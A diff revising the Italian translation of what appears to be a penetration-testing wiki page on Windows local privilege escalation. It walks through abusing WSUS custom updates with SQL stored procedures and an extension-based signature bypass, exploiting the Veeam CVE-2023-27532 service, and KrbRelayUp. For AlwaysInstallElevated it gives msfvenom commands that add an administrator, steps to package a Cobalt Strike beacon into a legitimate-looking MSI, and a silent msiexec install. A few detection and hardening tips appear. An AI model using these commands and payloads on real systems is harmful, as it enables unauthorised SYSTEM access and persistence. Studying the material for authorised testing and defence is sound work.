-Le definizioni delle procedure attive e il file `SoftwareDistributionPackage.xsd` installato sono utili per ricostruire metadati di aggiornamento validi. Il bundle padre e il payload figlio devono avere ciascuno `UpdateIdentity` (tipo di frammento `1`), `LocalizedProperties` (`4`) ed `ExtendedProperties` (`2`); acquisisci l’ID di revisione locale restituito da ogni chiamata a `spImportUpdate` e mantieni coerenti la relazione del bundle, i digest, le dimensioni, l’URL del contenuto e la revisione. Si tratta di un workflow di pubblicazione con stato, quindi una singola chiamata riuscita alla stored procedure non dimostra che l’esecuzione sia avvenuta lato client.<sup>[[38]](#references)</sup>
+Le definizioni delle procedure attive e il file `SoftwareDistributionPackage.xsd` installato sono utili per ricostruire metadati di aggiornamento validi. Un bundle padre e un payload figlio richiedono ciascuno `UpdateIdentity` (tipo di frammento `1`), `LocalizedProperties` (`4`) e `ExtendedProperties` (`2`); registra l'ID di revisione locale restituito da ogni chiamata a `spImportUpdate` e mantieni coerenti la relazione del bundle, i digest, le dimensioni, l'URL del contenuto e la revisione. Si tratta di un flusso di pubblicazione con stato: il successo di una singola chiamata a una stored procedure non dimostra l'esecuzione lato client.<sup>[[38]](#references)</sup>
 
-#### Creare, indirizzare e approvare l’aggiornamento
+#### <span class="translation-source-anchor" id="build-target-and-approve-the-update"></span>Creare, indirizzare e approvare l'aggiornamento
 
-Il workflow per gli aggiornamenti personalizzati usa procedure WSUS legittime come API di pubblicazione con privilegi limitati. Le transizioni di stato importanti sono:<sup>[[38]](#references)</sup>
+Il flusso di lavoro degli aggiornamenti personalizzati usa le procedure legittime di WSUS come API di pubblicazione con privilegi limitati. Le transizioni di stato importanti sono:<sup>[[38]](#references)</sup>
 
-| Fase | Stored procedure rilevanti |
+| Fase | Stored procedure pertinenti |
 | --- | --- |
-| Importare i metadati dell’aggiornamento | `spImportUpdate` |
-| Archiviare i frammenti XML dei prerequisiti, localizzati ed estesi | `spSaveXMLFragment` |
-| Associare il digest del contenuto al relativo URL controllato dall’attaccante | `spSetBatchURL` |
-| Elencare/creare un gruppo di computer e aggiungere il client | `spGetAllTargetGroups`, `spCreateTargetGroup`, `spGetComputerTargetByName`, `spAddComputerToTargetGroup` |
-| Approvare l’installazione per quel gruppo | `spDeployUpdate` con `@actionID = 0` e `@isAssigned = 1` |
+| Importare i metadati dell'aggiornamento | `spImportUpdate` |
+| Archiviare i frammenti XML dei prerequisiti, delle proprietà localizzate e delle proprietà estese | `spSaveXMLFragment` |
+| Associare il digest del contenuto al relativo URL controllato dall'attaccante | `spSetBatchURL` |
+| Elencare/creare un gruppo di computer e aggiungervi il client | `spGetAllTargetGroups`, `spCreateTargetGroup`, `spGetComputerTargetByName`, `spAddComputerToTargetGroup` |
+| Approvare l'installazione per quel gruppo | `spDeployUpdate` con `@actionID = 0` e `@isAssigned = 1` |
 
-Il nome del file, i digest, le dimensioni e l’handler `CommandLineInstallation` devono essere coerenti nei metadati e nei frammenti importati. Dopo aver assegnato l’URL del contenuto e il gruppo di destinazione, l’approvazione finale è simile alla seguente; usa identificatori di aggiornamento, gruppo e distribuzione nuovi invece di riutilizzare i GUID di esempio.<sup>[[38]](#references)[[39]](#references)</sup>
+Il nome del file, i digest, le dimensioni e il gestore `CommandLineInstallation` devono essere coerenti nei metadati e nei frammenti importati. Dopo aver assegnato l'URL del contenuto e il gruppo di destinazione, l'approvazione finale è simile alla seguente; usa identificatori nuovi per l'aggiornamento, il gruppo e la distribuzione, anziché riutilizzare i GUID dell'esempio.<sup>[[38]](#references)[[39]](#references)</sup>
 
 ```sql
 EXEC spDeployUpdate
@@ -325,9 +325,9 @@ EXEC spDeployUpdate
   @adminName = 'Administrator';
 ```
 
-#### Bypass della verifica della firma basato sull’estensione
+#### <span class="translation-source-anchor" id="extension-driven-signature-bypass"></span>Elusione della firma tramite estensione
 
-WSUS normalmente rifiuta contenuti eseguibili arbitrari non firmati. Tuttavia, in `C:\Program Files\Update Services\Services\Microsoft.UpdateServices.ContentSyncAgent.dll`, il percorso .NET `VerifyFile` imposta su false il flag di verifica del certificato quando il nome del file fornito termina con `.txt` o `.esd`; `CheckCertificateSignature` viene quindi ignorato senza prima verificare che i byte siano testo o un’immagine ESD legittima. Di conseguenza, un PE invariato, ad esempio chiamato `payload.exe.txt`, può superare la verifica del contenuto e venire successivamente avviato dal gestore di installazione a riga di comando dell’aggiornamento. Si tratta di un bug di confusione tra policy e tipo, non di una falsificazione della firma.<sup>[[39]](#references)</sup>
+Normalmente WSUS rifiuta contenuti eseguibili arbitrari non firmati. Tuttavia, in `C:\Program Files\Update Services\Services\Microsoft.UpdateServices.ContentSyncAgent.dll` il percorso .NET `VerifyFile` imposta su false il flag di controllo del certificato quando il nome del file fornito termina con `.txt` o `.esd`; `CheckCertificateSignature` viene quindi ignorato senza prima verificare che i byte siano testo o un'immagine ESD legittima. Di conseguenza, un PE invariato denominato, ad esempio, `payload.exe.txt` può superare la verifica del contenuto e in seguito essere avviato dal gestore di installazione da riga di comando dell'aggiornamento. Si tratta di un bug di confusione tra criteri e tipi, non di falsificazione di firme.<sup>[[39]](#references)</sup>
 
 ```csharp
 bool checkSignature = true;
@@ -337,11 +337,11 @@ if (checkSignature)
     CheckCertificateSignature(/* downloaded file */);
 ```
 
-#### Staging e automazione compatibili con BITS
+#### <span class="translation-source-anchor" id="bits-compatible-staging-and-automation"></span>Staging e automazione compatibili con BITS
 
-La chiamata a `spDeployUpdate` fa sì che WSUS recuperi il contenuto registrato. L'origine deve soddisfare le aspettative HTTP di BITS: un URL raggiungibile da solo non è sufficiente, perché il trasferimento utilizza un flusso iniziale `HEAD`/`GET` e richieste di byte-range. Un server senza supporto Range genera l'evento di sincronizzazione WSUS `EventId=364`, che indica che BITS richiede l'intestazione del protocollo Range.<sup>[[39]](#references)</sup>
+La chiamata a `spDeployUpdate` fa sì che WSUS scarichi il contenuto registrato. L'origine deve soddisfare le aspettative HTTP di BITS: un URL raggiungibile non è sufficiente, perché il trasferimento usa una sequenza iniziale `HEAD`/`GET` e richieste di intervalli di byte. Un server senza supporto per Range genera l'`EventId=364` di sincronizzazione WSUS, che indica che BITS richiede l'intestazione di protocollo Range.<sup>[[39]](#references)</sup>
 
-La PoC di ricerca [NotWSUSPicious](https://github.com/bagelByt3s/NotWSUSPicious) genera l'SQL necessario per la catena importazione/frammento/URL/gruppo/deployment, include un client MSSQL modificato per eseguirlo e fornisce `BitsWebServer.py` per lo staging dei contenuti. Un'invocazione minima in un lab autorizzato è:<sup>[[40]](#references)</sup>
+Il PoC di ricerca [NotWSUSPicious](https://github.com/bagelByt3s/NotWSUSPicious) genera l'SQL necessario per la catena di importazione/frammento/URL/gruppo/distribuzione, include un client MSSQL modificato per eseguirlo e fornisce `BitsWebServer.py` per lo staging dei contenuti. Un comando minimo per un laboratorio autorizzato è:<sup>[[40]](#references)</sup>
 
 ```bash
 python3 NotWSUSpicious.py \
@@ -355,40 +355,40 @@ python3 NotWSUSpicious.py \
 python3 BitsWebServer.py
 ```
 
-#### Esecuzione non presidiata e persistenza tramite retry
+#### <span class="translation-source-anchor" id="unattended-execution-and-retry-persistence"></span>Esecuzione non presidiata e persistenza tramite tentativi
 
-L'interazione lato client dipende dai criteri. `Computer Configuration > Administrative Templates > Windows Components > Windows Update > Configure Automatic Updates`, opzione `4 - Auto download and schedule install`, fa sì che un aggiornamento approvato venga scaricato e installato secondo la pianificazione configurata, senza che l'utente debba selezionarlo manualmente. Durante i test, un payload il cui aggiornamento era rimasto in stato non riuscito/incompleto veniva offerto di nuovo immediatamente dopo la chiusura del processo di callback, quindi il comportamento di retry può trasformarsi in persistenza tramite esecuzione ricorrente; è rumoroso perché il client mostra uno stato di aggiornamento non riuscito.<sup>[[39]](#references)</sup>
+L'interazione lato client dipende dai criteri. `Computer Configuration > Administrative Templates > Windows Components > Windows Update > Configure Automatic Updates`, l'opzione `4 - Auto download and schedule install`, fa sì che un aggiornamento approvato venga scaricato e installato secondo la pianificazione configurata, senza che l'utente debba selezionarlo manualmente. Durante i test, un payload il cui aggiornamento era rimasto non riuscito/incompleto è stato riproposto immediatamente dopo la chiusura del processo di callback, quindi i tentativi possono trasformarsi in una persistenza di esecuzione ricorrente; è un comportamento rumoroso, perché il client mostra uno stato di aggiornamento non riuscito.<sup>[[39]](#references)</sup>
 
-#### Punti di rilevamento e hardening
+#### <span class="translation-source-anchor" id="detection-and-hardening-pivots"></span>Spunti per il rilevamento e il rafforzamento delle difese
 
-I punti di controllo utili lato server e lato client in questa catena sono:<sup>[[39]](#references)</sup>
+Spunti utili lato server e lato client per questa catena:<sup>[[39]](#references)</sup>
 
-- Verificare l'esecuzione di `spCreateTargetGroup`, `spSetBatchURL` e `spDeployUpdate` in `SUSDB`; esaminare i nuovi gruppi di targeting, le origini di contenuti esterne, i payload di aggiornamento `.txt`/`.esd` e le distribuzioni effettuate da principal inattesi (in particolare account non computer).
-- Esaminare `C:\Program Files\Update Services\LogFiles` cercando `ContentSyncAgent`, `FileVerified`, l'errore di battitura `FileVerficationFailed` e `EventId=364`; correlare la verifica con l'estensione del payload e la firma del contenuto, senza fidarsi del suffisso.
-- Cercare installazioni di Windows Update che falliscono o vengono ritentate ripetutamente, nonché l'esecuzione di PE o attività di rete/processi figli inattesi da contenuti con nomi `.txt` o `.esd`.
-- Ove supportato, richiedere Extended Protection for Authentication per il servizio di database e limitare l'accesso di rete al database al server WSUS e ai sistemi amministrativi autorizzati. Ridurre al minimo e verificare i diritti `EXECUTE` sulle procedure di aggiornamento personalizzate.
+- Verificare in `SUSDB` l'esecuzione di `spCreateTargetGroup`, `spSetBatchURL` e `spDeployUpdate`; esaminare i nuovi gruppi di destinazione, le origini di contenuti esterne, i payload di aggiornamento `.txt`/`.esd` e le distribuzioni effettuate da entità non previste (in particolare account non computer).
+- Esaminare `C:\Program Files\Update Services\LogFiles` per trovare `ContentSyncAgent`, `FileVerified`, `FileVerficationFailed` (con l'errore ortografico) ed `EventId=364`; correlare la verifica all'estensione del payload e alla firma dei contenuti, anziché fidarsi del suffisso.
+- Cercare installazioni di Windows Update che continuano a non riuscire e vengono ritentate, nonché l'esecuzione di PE o attività di rete/processi figli inattese associate a contenuti con nomi `.txt` o `.esd`.
+- Se supportato, richiedere la Protezione estesa per l'autenticazione sul servizio database e limitare l'accesso di rete al database al server WSUS e ai sistemi amministrativi autorizzati. Ridurre al minimo e verificare i diritti `EXECUTE` sulle procedure di aggiornamento personalizzate.
 
-## Auto-updater di terze parti e IPC degli agent (local privesc)
+## <span class="translation-source-anchor" id="third-party-auto-updaters-and-agent-ipc-local-privesc"></span>Aggiornatori automatici di terze parti e IPC degli agenti (escalation dei privilegi locale)
 
-Molti agent aziendali espongono una superficie IPC localhost e un canale di aggiornamento privilegiato. Se è possibile forzare la registrazione a un server controllato dall'attaccante e l'updater si fida di una rogue root CA o applica controlli deboli sul signer, un utente locale può distribuire un MSI malevolo che il servizio SYSTEM installa. Vedi qui una tecnica generalizzata (basata sulla catena Netskope stAgentSvc – CVE-2025-0309):
+Molti agenti aziendali espongono un'interfaccia IPC su localhost e un canale di aggiornamento con privilegi elevati. Se è possibile forzare la registrazione verso un server controllato da un aggressore e l'aggiornatore si fida di una CA radice fraudolenta o esegue controlli deboli sul firmatario, un utente locale può fornire un MSI malevolo che il servizio SYSTEM installerà. Consulta qui una tecnica generalizzata (basata sulla catena stAgentSvc di Netskope – CVE-2025-0309):
 
 
 {{#ref}}
 abusing-auto-updaters-and-ipc.md
 {{#endref}}
 
-## Veeam Backup & Replication CVE-2023-27532 (SYSTEM tramite TCP 9401)
+## <span class="translation-source-anchor" id="veeam-backup--replication-cve-2023-27532-system-via-tcp-9401"></span>Veeam Backup & Replication CVE-2023-27532 (SYSTEM tramite TCP 9401)
 
 La descrizione originale specifica per versione e la nota di ricognizione erano:
 
-Veeam B&R < `11.0.1.1261` espone un servizio localhost su **TCP/9401** che elabora messaggi controllati dall'attaccante, consentendo l'esecuzione di comandi arbitrari come **NT AUTHORITY\SYSTEM**.<sup>[[12]](#references)</sup>
+Veeam B&R < `11.0.1.1261` espone un servizio localhost su **TCP/9401** che elabora messaggi controllati da un utente malintenzionato, consentendo l'esecuzione di comandi arbitrari come **NT AUTHORITY\SYSTEM**.<sup>[[12]](#references)</sup>
 
-- **Ricognizione**: verificare il listener e la versione, ad esempio con `netstat -ano | findstr 9401` e `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion`.
+- **Ricognizione**: verifica il listener e la versione, ad esempio con `netstat -ano | findstr 9401` e `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion`.
 
-Veeam Backup & Replication e Cloud Connect usano un servizio di backup principale su **TCP/9401 per impostazione predefinita**. [L'advisory di Veeam](https://www.veeam.com/kb4424) descrive la divulgazione non autenticata di credenziali cifrate del database di configurazione all'interno del perimetro di rete di backup; un PoC pubblico separato dimostra un percorso di command execution come **NT AUTHORITY\SYSTEM**.<sup>[[12]](#references)</sup> Il servizio potrebbe essere in ascolto oltre localhost, quindi verificane l'indirizzo effettivo e il PID.
+Veeam Backup & Replication e Cloud Connect usano un servizio di backup principale su **TCP/9401 per impostazione predefinita**. [L'avviso di Veeam](https://www.veeam.com/kb4424) descrive la divulgazione non autenticata di credenziali crittografate del database di configurazione all'interno del perimetro della rete di backup; un PoC pubblico separato dimostra un percorso di esecuzione di comandi come **NT AUTHORITY\SYSTEM**.<sup>[[12]](#references)</sup> Il servizio potrebbe essere associato a un indirizzo diverso da localhost, quindi controlla l'indirizzo effettivo e il PID.
 
-- **Ricognizione**: verificare che TCP/9401 appartenga a `Veeam.Backup.Service.exe`, quindi controllare il prodotto installato e i metadati delle patch. `netstat -ano | findstr 9401` e `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion` sono indizi, non una verifica completa delle patch.
-- **Prime versioni corrette**: Veeam indica **11a build 11.0.1.1261 P20230227** e **12 build 12.0.0.1420 P20230223** come le prime release corrette; le release precedenti sono vulnerabili. La sola versione file a quattro componenti non permette di distinguere una build base senza patch da una patch successiva sugli stessi numeri di build. Prima di considerare corretta una build di confine, verifica l'identificativo della patch rispetto alla [cronologia delle build del vendor](https://www.veeam.com/kb2680).
+- **Ricognizione**: verifica che TCP/9401 appartenga a `Veeam.Backup.Service.exe`, quindi esamina il prodotto installato e i metadati delle patch. `netstat -ano | findstr 9401` e `(Get-Item "C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Shell.exe").VersionInfo.FileVersion` sono indizi, non una verifica completa delle patch.
+- **Versioni minime corrette**: Veeam indica **11a build 11.0.1.1261 P20230227** e **12 build 12.0.0.1420 P20230223** come prime versioni corrette; le versioni precedenti sono vulnerabili. La sola versione del file a quattro componenti non consente di distinguere una build di base non corretta da una patch successiva applicata agli stessi numeri di build. Verifica l'identificatore della patch nella [cronologia delle build del fornitore](https://www.veeam.com/kb2680) prima di considerare corretta una build di confine.
 - **Exploit**: colloca un PoC come `VeeamHax.exe` insieme alle DLL Veeam richieste nella stessa directory, quindi attiva un payload SYSTEM tramite il socket locale:
 
 ```powershell
@@ -397,84 +397,84 @@ Veeam Backup & Replication e Cloud Connect usano un servizio di backup principal
 
 Il servizio esegue il comando come SYSTEM.
 
-La PoC citata dimostra l'esecuzione di comandi come SYSTEM quando sono soddisfatti i prerequisiti aggiuntivi; l'advisory del vendor descrive il problema di divulgazione delle credenziali.
+Il PoC citato dimostra l'esecuzione di comandi come SYSTEM quando sono soddisfatti i prerequisiti aggiuntivi; l'avviso del fornitore descrive il problema di divulgazione delle credenziali.
 
 ## KrbRelayUp
 
 La descrizione originale dell'ambiente predefinito era:
 
-Esiste una vulnerabilità di **local privilege escalation** negli ambienti Windows di **dominio** in condizioni specifiche. Queste condizioni includono ambienti in cui **LDAP signing non è applicato,** gli utenti possiedono diritti autonomi che consentono loro di configurare **Resource-Based Constrained Delegation (RBCD)** e gli utenti possono creare computer nel dominio. È importante notare che questi **requisiti** sono soddisfatti usando le **impostazioni predefinite**.
+Esiste una vulnerabilità di **escalation dei privilegi locale** negli ambienti Windows **di dominio** in condizioni specifiche. Tali condizioni includono ambienti in cui **la firma LDAP non è applicata,** gli utenti dispongono di diritti autonomi che consentono loro di configurare la **delega vincolata basata sulle risorse (RBCD),** e gli utenti possono creare computer nel dominio. È importante notare che questi **requisiti** sono soddisfatti con le **impostazioni predefinite**.
 
-Un local Kerberos relay può passare da un accesso con privilegi inferiori a una scrittura privilegiata nella directory quando un server COM appropriato si autentica e il principal inoltrato dispone dei diritti sull'oggetto di destinazione. [KrbRelay documents](https://github.com/cube0x0/KrbRelay) sia le scritture LDAP RBCD sia quelle `msDS-KeyCredentialLink` (shadow-credential); KrbRelayUp automatizza alcuni di questi percorsi. Una catena RBCD richiede i diritti di delega e sull'oggetto di destinazione pertinenti, mentre una catena shadow-credential richiede i diritti di scrittura delle chiavi di credenziali e un KDC che supporti il percorso di autenticazione tramite certificato. Nessuno dei due percorsi deriva dalla sola appartenenza al dominio.
+Un relay Kerberos locale può passare da un accesso con privilegi inferiori a una scrittura privilegiata nella directory quando un server COM idoneo esegue l'autenticazione e l'entità inoltrata dispone di diritti sull'oggetto di destinazione. [La documentazione di KrbRelay](https://github.com/cube0x0/KrbRelay) descrive sia le scritture LDAP RBCD sia quelle su `msDS-KeyCredentialLink` (credenziali shadow); KrbRelayUp automatizza alcuni di questi percorsi. Una catena RBCD richiede diritti di delega e sull'oggetto di destinazione pertinenti, mentre una catena basata su credenziali shadow richiede diritti di scrittura delle credenziali chiave e un KDC che supporti il percorso di autenticazione tramite certificato. Nessuno dei due percorsi è possibile per il solo fatto di appartenere al dominio.
 
-Verifica i criteri effettivi del DC per [LDAP signing](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-signing) e [LDAPS channel-binding](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding), l'ACL dell'oggetto dell'identità inoltrata e i livelli di autenticazione e impersonificazione della classe COM selezionata. Il tipo di accesso e il contesto delle credenziali del chiamante sono importanti: una sessione WinRM può comportarsi diversamente da un accesso interattivo o da un accesso con nuove credenziali. Anche il routing del firewall/OXID e gli aggiornamenti installati possono cambiare il risultato. Considera una policy permissiva o un'ACL corrispondente come elementi da verificare; l'enumerazione passiva non dovrebbe attivare COM coercion, l'autenticazione relay o scritture nella directory. Una shadow credential dell'account macchina può portare a un ticket macchina e, solo se l'account dispone dei diritti di replica della directory richiesti, a un percorso DCSync separato.
+Verifica i criteri effettivi del DC per la [firma LDAP](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-signing) e il [channel binding LDAPS](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding), l'ACL dell'oggetto dell'identità inoltrata e i livelli di autenticazione e rappresentazione della classe COM selezionata. Il tipo di accesso e il contesto delle credenziali del chiamante sono importanti: una sessione WinRM può comportarsi diversamente da un accesso interattivo o con nuove credenziali. Anche il firewall, l’instradamento OXID e gli aggiornamenti installati possono modificare il risultato. Considera una policy permissiva o un ACL corrispondente come elementi da sottoporre a revisione; l’enumerazione passiva non dovrebbe attivare coercizione COM, autenticazione relay o scritture nella directory. Una credenziale shadow dell’account computer può consentire di ottenere un ticket macchina e, solo se l’account dispone dei diritti di replica della directory necessari, di seguire un percorso DCSync distinto.
 
-Trova l'**exploit in** [**https://github.com/Dec0ne/KrbRelayUp**](https://github.com/Dec0ne/KrbRelayUp)
+Trova l’**exploit in** [**https://github.com/Dec0ne/KrbRelayUp**](https://github.com/Dec0ne/KrbRelayUp)
 
-Per ulteriori informazioni sul flusso dell'attacco, consulta [https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/)<sup>[[36]](#references)</sup>
+Per ulteriori informazioni sul flusso dell’attacco, consulta [https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation/)<sup>[[36]](#references)</sup>
 
 ## AlwaysInstallElevated
 
-**Se** queste 2 chiavi del Registro sono **abilitate** (il valore è **0x1**), gli utenti con qualsiasi livello di privilegio possono **installare** (eseguire) file `*.msi` come NT AUTHORITY\\**SYSTEM**.
+**Se** questi 2 valori del Registro sono **abilitati** (il valore è **0x1**), gli utenti con qualsiasi livello di privilegio possono **installare** (eseguire) file `*.msi` come NT AUTHORITY\\**SYSTEM**.
 
 ```bash
 reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
 ```
 
-### Payload di Metasploit
+### <span class="translation-source-anchor" id="metasploit-payloads"></span>Payload di Metasploit
 
 ```bash
 msfvenom -p windows/adduser USER=rottenadmin PASS=P@ssword123! -f msi-nouac -o alwe.msi #No uac format
 msfvenom -p windows/adduser USER=rottenadmin PASS=P@ssword123! -f msi -o alwe.msi #Using the msiexec the uac won't be prompted
 ```
 
-Se hai una sessione meterpreter, puoi automatizzare questa tecnica usando il modulo **`exploit/windows/local/always_install_elevated`**
+Se hai una sessione Meterpreter, puoi automatizzare questa tecnica usando il modulo **`exploit/windows/local/always_install_elevated`**
 
 ### PowerUP
 
-Usa il comando `Write-UserAddMSI` di power-up per creare nella directory corrente un file binario MSI di Windows per l'escalation dei privilegi. Questo script genera un programma di installazione MSI precompilato che richiede l'aggiunta di un utente/gruppo (quindi ti servirà l'accesso GIU):
+Usa il comando `Write-UserAddMSI` di PowerUp per creare nella directory corrente un binario MSI di Windows che consenta di elevare i privilegi. Questo script genera un programma di installazione MSI precompilato che richiede di aggiungere un utente o un gruppo (quindi sarà necessario l’accesso alla GUI):
 
 ```
 Write-UserAddMSI
 ```
 
-Esegui semplicemente il binario creato per elevare i privilegi.
+Esegui il binario creato per elevare i privilegi.
 
 ### MSI Wrapper
 
-Leggi questo tutorial per imparare a creare un MSI wrapper usando questi strumenti. Nota che puoi racchiudere un file "**.bat**" se vuoi **solo** **eseguire** **righe di comando**
+Leggi questa esercitazione per scoprire come creare un wrapper MSI usando questo strumento. Nota che puoi racchiudere un file "**.bat**" se vuoi **solo** **eseguire** **righe di comando**
 
 
 {{#ref}}
 msi-wrapper.md
 {{#endref}}
 
-### Create MSI with WIX
+### <span class="translation-source-anchor" id="create-msi-with-wix"></span>Creare un MSI con WIX
 
 
 {{#ref}}
 create-msi-with-wix.md
 {{#endref}}
 
-### Create MSI with Visual Studio
+### <span class="translation-source-anchor" id="create-msi-with-visual-studio"></span>Creare un MSI con Visual Studio
 
-- **Genera** con Cobalt Strike o Metasploit un **nuovo payload Windows EXE TCP** in `C:\privesc\beacon.exe`
+- **Genera** con Cobalt Strike o Metasploit un **nuovo payload TCP EXE per Windows** in `C:\privesc\beacon.exe`
 - Apri **Visual Studio**, seleziona **Create a new project** e digita "installer" nella casella di ricerca. Seleziona il progetto **Setup Wizard** e fai clic su **Next**.
-- Assegna un nome al progetto, ad esempio **AlwaysPrivesc**, usa **`C:\privesc`** come percorso, seleziona **place solution and project in the same directory** e fai clic su **Create**.
-- Continua a fare clic su **Next** fino ad arrivare al passaggio 3 di 4 (selezione dei file da includere). Fai clic su **Add** e seleziona il payload Beacon appena generato. Poi fai clic su **Finish**.
-- Seleziona il progetto **AlwaysPrivesc** in **Solution Explorer** e, in **Properties**, cambia **TargetPlatform** da **x86** a **x64**.
-  - Puoi modificare anche altre proprietà, come **Author** e **Manufacturer**, per far sembrare l'app installata più legittima.
-- Fai clic con il tasto destro sul progetto e seleziona **View > Custom Actions**.
-- Fai clic con il tasto destro su **Install** e seleziona **Add Custom Action**.
-- Fai doppio clic su **Application Folder**, seleziona il file **beacon.exe** e fai clic su **OK**. In questo modo il payload Beacon verrà eseguito non appena viene avviato il programma di installazione.
-- In **Custom Action Properties**, imposta **Run64Bit** su **True**.
-- Infine, **compila il progetto**.
-  - Se viene visualizzato l'avviso `File 'beacon-tcp.exe' targeting 'x64' is not compatible with the project's target platform 'x86'`, assicurati di aver impostato la piattaforma su x64.
+- Assegna un nome al progetto, ad esempio **AlwaysPrivesc**, usa **`C:\privesc`** come percorso, seleziona **colloca soluzione e progetto nella stessa directory** e fai clic su **Crea**.
+- Fai clic su **Next** finché non arrivi al passaggio 3 di 4 (scelta dei file da includere). Fai clic su **Add** e seleziona il payload Beacon appena generato. Poi fai clic su **Finish**.
+- Seleziona il progetto **AlwaysPrivesc** in **Esplora soluzioni** e, nella sezione **Proprietà**, modifica **TargetPlatform** da **x86** a **x64**.
+  - Ci sono altre proprietà che puoi modificare, come **Autore** e **Produttore** , che possono far sembrare più legittima l'app installata.
+- Fai clic con il pulsante destro del mouse sul progetto e seleziona **Visualizza > Azioni personalizzate**.
+- Fai clic con il pulsante destro del mouse su **Installazione** e seleziona **Aggiungi azione personalizzata**.
+- Fai doppio clic su **Cartella applicazione**, seleziona il file **beacon.exe** e fai clic su **OK**. In questo modo il payload beacon verrà eseguito non appena viene avviato il programma di installazione.
+- In **Proprietà azione personalizzata**, imposta **Run64Bit** su **True**.
+- Infine, **compilalo**.
+  - Se viene visualizzato l'avviso `File 'beacon-tcp.exe' targeting 'x64' is not compatible with the project's target platform 'x86'`, assicurati di impostare la piattaforma su x64.
 
-### MSI Installation
+### <span class="translation-source-anchor" id="msi-installation"></span>Installazione MSI
 
-Per eseguire l'**installazione** del file `.msi` malevolo in **background:**
+Per eseguire l'**installazione** del file `.msi` dannoso in **background:**
 
 ```
 msiexec /quiet /qn /i C:\Users\Steve.INFERNO\Downloads\alwe.msi
@@ -482,11 +482,11 @@ msiexec /quiet /qn /i C:\Users\Steve.INFERNO\Downloads\alwe.msi
 
 Per sfruttare questa vulnerabilità puoi usare: _exploit/windows/local/always_install_elevated_
 
-## Antivirus e rilevatori
+## <span class="translation-source-anchor" id="antivirus-and-detectors"></span>Antivirus e rilevatori
 
-### Impostazioni di audit
+### <span class="translation-source-anchor" id="audit-settings"></span>Impostazioni di controllo
 
-Queste impostazioni determinano cosa viene **registrato**, quindi è importante prestare attenzione.
+Queste impostazioni determinano cosa viene **registrato**, quindi è opportuno prestare attenzione.
 
 ```
 reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\Audit
@@ -494,7 +494,7 @@ reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System\Audit
 
 ### WEF
 
-Windows Event Forwarding: è utile sapere dove vengono inviati i log.
+Windows Event Forwarding: è utile sapere a quali destinazioni vengono inviati i log.
 
 ```bash
 reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\SubscriptionManager
@@ -502,7 +502,7 @@ reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\Subs
 
 ### LAPS
 
-**LAPS** è progettato per la **gestione delle password degli account Administrator locali**, garantendo che ogni password sia **univoca, casuale e aggiornata regolarmente** sui computer aggiunti a un dominio. Queste password vengono archiviate in modo sicuro in Active Directory e possono essere consultate solo dagli utenti a cui sono state concesse autorizzazioni sufficienti tramite ACL, consentendo loro di visualizzare le password di amministratore locali se autorizzati.
+**LAPS** è progettato per la **gestione delle password degli amministratori locali**, garantendo che ogni password sia **univoca, casuale e aggiornata regolarmente** sui computer aggiunti a un dominio. Queste password vengono archiviate in modo sicuro in Active Directory e possono essere consultate solo dagli utenti a cui sono state concesse autorizzazioni sufficienti tramite ACL, che consentono loro di visualizzare le password degli amministratori locali se autorizzati.
 
 
 {{#ref}}
@@ -511,23 +511,23 @@ reg query HKLM\Software\Policies\Microsoft\Windows\EventLog\EventForwarding\Subs
 
 ### WDigest
 
-Se attivo, **le password in chiaro vengono archiviate in LSASS** (Local Security Authority Subsystem Service).\
+Se attivo, **le password in testo non crittografato vengono archiviate in LSASS** (Local Security Authority Subsystem Service).\
 [**Ulteriori informazioni su WDigest in questa pagina**](../stealing-credentials/credentials-protections.md#wdigest).
 
 ```bash
 reg query 'HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest' /v UseLogonCredential
 ```
 
-### Protezione LSA
+### <span class="translation-source-anchor" id="lsa-protection"></span>Protezione LSA
 
-A partire da **Windows 8.1**, Microsoft ha introdotto una protezione avanzata per la Local Security Authority (LSA) per **bloccare** i tentativi da parte di processi non attendibili di **leggerne la memoria** o iniettarvi codice, proteggendo ulteriormente il sistema.\
-[**Maggiori informazioni sulla protezione LSA qui**](../stealing-credentials/credentials-protections.md#lsa-protection).
+A partire da **Windows 8.1**, Microsoft ha introdotto una protezione avanzata per l'autorità di sicurezza locale (LSA) per **impedire** ai processi non attendibili di tentare di **leggerne la memoria** o iniettarvi codice, proteggendo ulteriormente il sistema.\
+[**Ulteriori informazioni sulla protezione LSA sono disponibili qui**](../stealing-credentials/credentials-protections.md#lsa-protection).
 
 ```bash
 reg query 'HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\LSA' /v RunAsPPL
 ```
 
-### Credentials Guard
+### <span class="translation-source-anchor" id="credentials-guard"></span>Credential Guard
 
 **Credential Guard** è stato introdotto in **Windows 10**. Il suo scopo è proteggere le credenziali memorizzate su un dispositivo da minacce come gli attacchi pass-the-hash. [**Qui sono disponibili ulteriori informazioni su Credential Guard.**](../stealing-credentials/credentials-protections.md#credential-guard)
 
